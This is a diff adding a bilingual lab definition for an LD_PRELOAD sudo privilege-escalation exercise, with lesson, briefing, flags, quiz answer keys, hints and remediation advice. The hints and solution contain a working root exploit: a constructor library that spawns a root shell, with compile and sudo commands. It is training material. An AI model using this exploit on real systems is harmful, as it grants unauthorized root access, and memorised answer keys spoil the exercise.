@@ -1,0 +1,302 @@
+id: pe05-ldpreload
+path: privesc
+area: privesc
+level: medio
+score: 5
+order: 5
+tags: [privesc, sudo, ld_preload, env_keep]
+guides: [linux-base, privesc-linux, report]
+cwes: [426, 250]
+title: {it: "PE05 · Da utente a root con sudo che conserva LD_PRELOAD", en: "PE05 · From user to root with sudo that keeps LD_PRELOAD"}
+summary:
+  it: "Una regola sudo malconfigurata conserva la variabile LD_PRELOAD. Scrivi una minuscola libreria con un costruttore, la fai precaricare dal comando autorizzato e il tuo codice gira come root."
+  en: "A misconfigured sudo rule preserves the LD_PRELOAD variable. You write a tiny library with a constructor, have the allowed command preload it, and your code runs as root."
+lesson:
+  it: |
+    ## Cos'è LD_PRELOAD
+    Prima che un programma dinamico parta, il **linker dinamico** (`ld.so`) carica le librerie di cui ha
+    bisogno. La variabile d'ambiente **`LD_PRELOAD`** permette di indicare una libreria **da caricare per
+    prima**, prima di tutte le altre. È un meccanismo legittimo (debug, profiling), ma potente: il codice
+    precaricato gira **dentro** il processo bersaglio, con i suoi privilegi.
+
+    ## Il costruttore di libreria
+    In C puoi marcare una funzione con `__attribute__((constructor))`: il linker dinamico la esegue
+    **automaticamente al momento del caricamento** della libreria, prima ancora che parta il `main` del
+    programma. Unendo le due cose: se riesci a far precaricare una tua libreria da un programma che gira
+    **come root**, il tuo costruttore gira **come root**.
+
+    ## Perché normalmente non funziona (e perché qui sì)
+    Per sicurezza `ld.so` **ignora** `LD_PRELOAD` quando un binario è SUID/SGID (flag *AT_SECURE*). E `sudo`,
+    di default, con `env_reset` **ripulisce** l'ambiente: `LD_PRELOAD` viene cancellata. Due difese che di
+    solito bastano.
+
+    Il difetto di questo lab è una riga nei sudoers:
+    ```
+    Defaults env_keep += "LD_PRELOAD"
+    ```
+    `env_keep` dice a `sudo` di **conservare** certe variabili attraverso `env_reset`. Qui qualcuno ci ha
+    aggiunto proprio `LD_PRELOAD`. Risultato: quando lanci `sudo <comando>`, la tua `LD_PRELOAD` sopravvive e
+    il comando — eseguito **come root** da sudo (quindi non è una transizione SUID, *AT_SECURE* è 0) —
+    precarica la tua libreria. Il costruttore parte come root.
+
+    ## Attenzione alla ricorsione (il dettaglio che fa fallire quasi tutti)
+    Il costruttore tipicamente chiama `system("...")`, che a sua volta lancia `/bin/sh`. Ma quella nuova shell
+    **eredita l'ambiente**, `LD_PRELOAD` compresa: ricaricherebbe la tua libreria, che richiamerebbe di nuovo
+    il costruttore... all'infinito (un *fork-bomb*). La regola d'oro: **come primissima istruzione** del
+    costruttore chiama `unsetenv("LD_PRELOAD")`, così le shell figlie non ritriggerano il preload.
+
+    La guida *Privilege escalation Linux* ha la checklist completa: `sudo -l` e le variabili `env_keep` sono
+    tra le prime voci.
+  en: |
+    ## What LD_PRELOAD is
+    Before a dynamically linked program starts, the **dynamic linker** (`ld.so`) loads the libraries it needs.
+    The **`LD_PRELOAD`** environment variable lets you name a library to be **loaded first**, ahead of all the
+    others. It is a legitimate mechanism (debugging, profiling) but a powerful one: the preloaded code runs
+    **inside** the target process, with its privileges.
+
+    ## The library constructor
+    In C you can tag a function with `__attribute__((constructor))`: the dynamic linker runs it
+    **automatically when the library is loaded**, even before the program's `main` starts. Put the two
+    together: if you can get a program that runs **as root** to preload a library of yours, your constructor
+    runs **as root**.
+
+    ## Why it normally fails (and why it works here)
+    For safety `ld.so` **ignores** `LD_PRELOAD` when a binary is SUID/SGID (the *AT_SECURE* flag). And `sudo`,
+    by default, with `env_reset` **wipes** the environment: `LD_PRELOAD` is removed. Two defenses that usually
+    suffice.
+
+    This lab's flaw is one line in sudoers:
+    ```
+    Defaults env_keep += "LD_PRELOAD"
+    ```
+    `env_keep` tells `sudo` to **preserve** certain variables across `env_reset`. Here someone added
+    `LD_PRELOAD` to it. The result: when you run `sudo <command>`, your `LD_PRELOAD` survives and the command
+    — run **as root** by sudo (so it is not a SUID transition, *AT_SECURE* is 0) — preloads your library. The
+    constructor fires as root.
+
+    ## Mind the recursion (the detail that trips up nearly everyone)
+    The constructor typically calls `system("...")`, which in turn spawns `/bin/sh`. But that new shell
+    **inherits the environment**, `LD_PRELOAD` included: it would reload your library, which would call the
+    constructor again... forever (a *fork bomb*). The golden rule: as the **very first statement** of the
+    constructor call `unsetenv("LD_PRELOAD")`, so child shells do not re-trigger the preload.
+
+    The *Linux privilege escalation* guide has the full checklist: `sudo -l` and `env_keep` variables are
+    among the first items.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo di gestione servizi della *Ditta Morandi*, **10.66.35.10**,
+    con le credenziali **utente / utente**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. all'utente è stato concesso un permesso `sudo` su un comando di gestione servizi, ma la configurazione
+       sudo conserva una variabile d'ambiente pericolosa: sfruttala per **diventare root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **quale variabile d'ambiente** viene conservata,
+       **quale impostazione** di sudo la conserva e **quale attributo C** esegue il tuo codice al caricamento.
+
+    Nota: sulla macchina è installato un compilatore (`gcc`): la libreria la compili **lì dentro**.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s service-management node, **10.66.35.10**, with the
+    credentials **utente / utente**.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. the user has been granted a `sudo` permission on a service-management command, but the sudo
+       configuration preserves a dangerous environment variable: abuse it to **become root**;
+    3. read the final flag (`/root/root.txt`) and note **which environment variable** is preserved,
+       **which sudo setting** preserves it and **which C attribute** runs your code on load.
+
+    Note: a compiler (`gcc`) is installed on the box: you build the library **right there**.
+networks:
+  - {name: lan, subnet: 10.66.35.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.35.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: envvar, points: 5, prompt: {it: "Quale variabile d'ambiente viene conservata da sudo e sfruttata per l'escalation?", en: "Which environment variable is preserved by sudo and abused for the escalation?"}, answers: ["LD_PRELOAD", "ld_preload", "re:[Ll][Dd]_?[Pp][Rr][Ee][Ll][Oo][Aa][Dd]"]}
+  - {id: setting, points: 5, prompt: {it: "Quale impostazione dei sudoers fa sì che le variabili d'ambiente vengano conservate?", en: "Which sudoers setting causes environment variables to be preserved?"}, answers: ["env_keep", "envkeep", "re:[Ee][Nn][Vv]_?[Kk][Ee][Ee][Pp]"]}
+  - {id: attributo, points: 10, prompt: {it: "Quale attributo C fa eseguire la tua funzione automaticamente al caricamento della libreria?", en: "Which C attribute makes your function run automatically when the library is loaded?"}, answers: ["constructor", "__attribute__((constructor))", "re:[Cc]onstructor"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso, il primo comando della checklist privesc è `sudo -l`. Oltre alla regola NOPASSWD su `/usr/sbin/service`, guarda la riga `env_keep`: conserva `LD_PRELOAD`.", en: "After login, the first command of the privesc checklist is `sudo -l`. Besides the NOPASSWD rule on `/usr/sbin/service`, look at the `env_keep` line: it preserves `LD_PRELOAD`."}}
+  - {cost: 5, text: {it: "`LD_PRELOAD` fa precaricare una libreria dentro il processo. Scrivi una libreria C con una funzione `__attribute__((constructor))`: gira al caricamento, come root. PRIMA istruzione obbligatoria: `unsetenv(\"LD_PRELOAD\")`, altrimenti `system()` rilancia una shell che ricarica la libreria all'infinito.", en: "`LD_PRELOAD` preloads a library into the process. Write a C library with an `__attribute__((constructor))` function: it runs on load, as root. Mandatory FIRST statement: `unsetenv(\"LD_PRELOAD\")`, otherwise `system()` respawns a shell that reloads the library forever."}}
+  - {cost: 8, text: {it: "Compila con `gcc -fPIC -shared -o /tmp/x.so /tmp/x.c -nostartfiles`, poi lancia il comando autorizzato passando la variabile: `sudo -n LD_PRELOAD=/tmp/x.so /usr/sbin/service --status-all 2>/dev/null`. Il costruttore stampa `/root/root.txt`.", en: "Compile with `gcc -fPIC -shared -o /tmp/x.so /tmp/x.c -nostartfiles`, then run the allowed command passing the variable: `sudo -n LD_PRELOAD=/tmp/x.so /usr/sbin/service --status-all 2>/dev/null`. The constructor prints `/root/root.txt`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.35.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # accenna alla gestione dei servizi via sudo
+    id                              # utente normale, nessun gruppo speciale
+    ```
+
+    ## 2. Enumera i permessi sudo
+    Il primo controllo della checklist privesc:
+    ```
+    sudo -l
+    ```
+    Risultato (le due righe che contano):
+    ```
+    Matching Defaults entries for utente on box:
+        env_reset, env_keep+="LD_PRELOAD"
+
+    User utente may run the following commands on box:
+        (root) NOPASSWD: /usr/sbin/service
+    ```
+    Due cose insieme: puoi eseguire `/usr/sbin/service` **come root senza password**, e sudo **conserva**
+    `LD_PRELOAD` (`env_keep`). Questa combinazione è la vulnerabilità.
+
+    ## 3. Perché porta a root
+    `LD_PRELOAD` fa precaricare una libreria dentro il processo. Una funzione marcata
+    `__attribute__((constructor))` viene eseguita dal linker dinamico **al caricamento**, prima del `main`.
+    Siccome è `sudo` a lanciare `service` **come root** (uid reale 0, quindi *AT_SECURE* è 0 e `ld.so` onora
+    `LD_PRELOAD`), il costruttore gira **come root**.
+
+    ## 4. La libreria (C ESATTO)
+    Crea il sorgente. La prima riga del costruttore è **la chiave**:
+    ```
+    cat > /tmp/x.c <<'EOF'
+    #include <stdlib.h>
+    #include <unistd.h>
+    __attribute__((constructor)) void init(void){
+        unsetenv("LD_PRELOAD");       /* DEVE essere la prima: evita il ri-trigger quando system() lancia sh */
+        setgid(0); setuid(0);
+        system("cat /root/root.txt");
+    }
+    EOF
+    ```
+    Perché `unsetenv("LD_PRELOAD")` per prima? Il costruttore chiama `system("cat /root/root.txt")`, che
+    lancia `/bin/sh`. Quella shell **eredita l'ambiente**: se `LD_PRELOAD` fosse ancora impostata, `ld.so`
+    ricaricherebbe la tua libreria nella shell, il costruttore ripartirebbe, richiamerebbe `system()`...
+    ricorsione infinita / fork-bomb. Togliendo `LD_PRELOAD` **prima** di qualunque `system()`, le shell figlie
+    non ritriggerano il preload: la flag viene stampata **una sola volta**. `setgid(0); setuid(0)` assicurano
+    uid/gid reali a 0 così la shell non abbassa i privilegi.
+
+    ## 5. Compila ed esegui
+    ```
+    gcc -fPIC -shared -o /tmp/x.so /tmp/x.c -nostartfiles
+    sudo -n LD_PRELOAD=/tmp/x.so /usr/sbin/service --status-all 2>/dev/null
+    # -> stampa il contenuto di /root/root.txt (il costruttore gira come root)
+    ```
+    `-fPIC -shared` produce la libreria; `-nostartfiles` evita di linkare i file di avvio (non servono: il
+    costruttore è richiamato da `ld.so` via `.init_array`). `--status-all` è innocuo: il costruttore stampa la
+    flag prima che `service` faccia qualsiasi cosa, e `2>/dev/null` silenzia il rumore del comando.
+
+    Per una **shell di root interattiva** basta cambiare il `system()`:
+    ```
+    cat > /tmp/x.c <<'EOF'
+    #include <stdlib.h>
+    #include <unistd.h>
+    __attribute__((constructor)) void init(void){
+        unsetenv("LD_PRELOAD");
+        setgid(0); setuid(0);
+        system("/bin/bash -p");
+    }
+    EOF
+    gcc -fPIC -shared -o /tmp/x.so /tmp/x.c -nostartfiles
+    sudo -n LD_PRELOAD=/tmp/x.so /usr/sbin/service --status-all
+    id                              # uid=0(root)
+    cat /root/root.txt
+    ```
+
+    ## Perché succede e come si corregge
+    - **`env_keep` con `LD_PRELOAD`** (CWE-426 *Untrusted Search Path* applicata alle librerie, CWE-250
+      *esecuzione con privilegi non necessari*): conservare `LD_PRELOAD` (o `LD_LIBRARY_PATH`) attraverso sudo
+      annulla la protezione di `env_reset` e regala una shell di root. Rimedio: **mai** mettere `LD_PRELOAD`
+      in `env_keep`; lasciare attivo `env_reset` (il default) e ripulire l'ambiente.
+    - **`sudo` su un comando che carica codice**: qualunque binario dinamico eseguito via sudo con
+      `LD_PRELOAD` conservata è sfruttabile, non solo `service`. Rimedio: diritti sudo **minimi**, senza
+      variabili pericolose preservate; se serve davvero gestire servizi, valutare `systemctl` con policy
+      Polkit mirate invece di un `sudo` generico.
+    - In generale: `Defaults env_reset` + `secure_path` fisso, e nessun `env_keep` di variabili del linker.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.35.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # mentions managing services via sudo
+    id                              # a normal user, no special groups
+    ```
+
+    ## 2. Enumerate sudo permissions
+    The first check of the privesc checklist:
+    ```
+    sudo -l
+    ```
+    Result (the two lines that matter):
+    ```
+    Matching Defaults entries for utente on box:
+        env_reset, env_keep+="LD_PRELOAD"
+
+    User utente may run the following commands on box:
+        (root) NOPASSWD: /usr/sbin/service
+    ```
+    Two things together: you can run `/usr/sbin/service` **as root without a password**, and sudo
+    **preserves** `LD_PRELOAD` (`env_keep`). This combination is the vulnerability.
+
+    ## 3. Why it leads to root
+    `LD_PRELOAD` preloads a library into the process. A function tagged `__attribute__((constructor))` is run
+    by the dynamic linker **on load**, before `main`. Since it is `sudo` that launches `service` **as root**
+    (real uid 0, so *AT_SECURE* is 0 and `ld.so` honours `LD_PRELOAD`), the constructor runs **as root**.
+
+    ## 4. The library (EXACT C)
+    Create the source. The first line of the constructor is **the key**:
+    ```
+    cat > /tmp/x.c <<'EOF'
+    #include <stdlib.h>
+    #include <unistd.h>
+    __attribute__((constructor)) void init(void){
+        unsetenv("LD_PRELOAD");       /* MUST be first: prevents re-trigger when system() spawns sh */
+        setgid(0); setuid(0);
+        system("cat /root/root.txt");
+    }
+    EOF
+    ```
+    Why `unsetenv("LD_PRELOAD")` first? The constructor calls `system("cat /root/root.txt")`, which spawns
+    `/bin/sh`. That shell **inherits the environment**: if `LD_PRELOAD` were still set, `ld.so` would reload
+    your library into the shell, the constructor would fire again, call `system()` again... infinite
+    recursion / fork bomb. By removing `LD_PRELOAD` **before** any `system()`, child shells do not re-trigger
+    the preload: the flag is printed **exactly once**. `setgid(0); setuid(0)` make the real uid/gid 0 so the
+    shell does not drop privileges.
+
+    ## 5. Compile and run
+    ```
+    gcc -fPIC -shared -o /tmp/x.so /tmp/x.c -nostartfiles
+    sudo -n LD_PRELOAD=/tmp/x.so /usr/sbin/service --status-all 2>/dev/null
+    # -> prints the contents of /root/root.txt (the constructor runs as root)
+    ```
+    `-fPIC -shared` builds the library; `-nostartfiles` skips linking the startup files (not needed: the
+    constructor is called by `ld.so` via `.init_array`). `--status-all` is harmless: the constructor prints
+    the flag before `service` does anything, and `2>/dev/null` silences the command's noise.
+
+    For an **interactive root shell** just change the `system()`:
+    ```
+    cat > /tmp/x.c <<'EOF'
+    #include <stdlib.h>
+    #include <unistd.h>
+    __attribute__((constructor)) void init(void){
+        unsetenv("LD_PRELOAD");
+        setgid(0); setuid(0);
+        system("/bin/bash -p");
+    }
+    EOF
+    gcc -fPIC -shared -o /tmp/x.so /tmp/x.c -nostartfiles
+    sudo -n LD_PRELOAD=/tmp/x.so /usr/sbin/service --status-all
+    id                              # uid=0(root)
+    cat /root/root.txt
+    ```
+
+    ## Why it happens and how to fix it
+    - **`env_keep` with `LD_PRELOAD`** (CWE-426 *Untrusted Search Path* applied to libraries, CWE-250
+      *execution with unnecessary privileges*): preserving `LD_PRELOAD` (or `LD_LIBRARY_PATH`) across sudo
+      cancels the `env_reset` protection and hands out a root shell. Fix: **never** put `LD_PRELOAD` in
+      `env_keep`; keep `env_reset` on (the default) and scrub the environment.
+    - **`sudo` on a command that loads code**: any dynamically linked binary run through sudo with
+      `LD_PRELOAD` preserved is exploitable, not just `service`. Fix: **minimal** sudo rights, with no
+      dangerous variables preserved; if service management is really needed, consider `systemctl` with
+      targeted Polkit policy instead of a generic `sudo`.
+    - In general: `Defaults env_reset` + a fixed `secure_path`, and no `env_keep` of linker variables.
